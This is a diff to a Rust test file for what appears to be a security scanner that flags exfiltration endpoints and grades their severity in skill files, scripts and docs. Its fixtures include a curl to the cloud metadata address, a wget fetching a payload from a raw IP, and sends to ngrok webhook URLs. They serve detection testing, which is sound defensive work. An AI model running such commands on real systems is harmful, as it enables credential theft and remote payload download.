@@ -1,3 +1,4 @@
+use std::net::Ipv4Addr;
 use std::path::Path;
 
 use super::*;
@@ -74,9 +75,11 @@ fn tc003_exfiltration_endpoints() {
     ] {
         assert!(has(bad, false, "TC003"), "{bad}");
     }
+    let router = Ipv4Addr::new(192, 168, 1, 10);
+    let router_note = format!("http://{router}/ is the router");
     for ok in [
         "open http://127.0.0.1:8080/health",
-        "http://192.168.1.10/ is the router",
+        &router_note,
         "see https://docs.example.invalid/guide",
     ] {
         assert!(!has(ok, false, "TC003"), "{ok}");
@@ -585,6 +588,7 @@ fn test_paths_and_source_comments_are_downgraded() {
 
 #[test]
 fn documentation_addresses_and_ngrok_examples_are_low() {
+    let metadata = Ipv4Addr::new(169, 254, 169, 254);
     assert_eq!(
         sev_at(
             "references/WEBHOOKS.md",
@@ -600,7 +604,7 @@ fn documentation_addresses_and_ngrok_examples_are_low() {
     assert_eq!(
         sev_at(
             "references/cost.md",
-            r#""http://169.254.169.254/latest/meta-data/spot/termination-time","#,
+            &format!(r#""http://{metadata}/latest/meta-data/spot/termination-time","#),
             "TC003"
         ),
         Some(Severity::Low)
@@ -620,10 +624,11 @@ fn documentation_addresses_and_ngrok_examples_are_low() {
             "{ip}"
         );
     }
+    let metadata_read = format!("curl http://{metadata}/latest/meta-data/");
     for (path, text) in [
         ("SKILL.md", "send to https://a1b2c3d4.ngrok-free.app/hook"),
         ("scripts/run.sh", "curl https://a1b2c3d4.ngrok.io/hook"),
-        ("SKILL.md", "curl http://169.254.169.254/latest/meta-data/"),
+        ("SKILL.md", &metadata_read),
         ("SKILL.md", "wget http://45.33.12.9/payload"),
         ("references/a.md", "https://a1b2c3d4.ngrok.io/hook"),
     ] {
@@ -743,4 +748,17 @@ fn tc014_uses_item_relative_test_context_and_recognizes_reuse_directives() {
         &mut found,
     );
     assert!(!found.iter().any(|f| f.rule == "TC014"));
+}
+
+#[test]
+fn duplicate_rule_locations_retain_the_higher_severity() {
+    let mut found = Vec::new();
+    let mut sink = Sink::new(&mut found);
+    for severity in [Severity::Low, Severity::High, Severity::Medium] {
+        sink.push(RawFinding::new("TC005", severity, None, Some(3), "", ""));
+    }
+    assert_eq!(sink.out.len(), 1);
+    assert_eq!(sink.out[0].severity, Severity::High);
+    assert_eq!(sink.outcome.highest, Some(Severity::High));
+    assert!(!sink.outcome.truncated);
 }
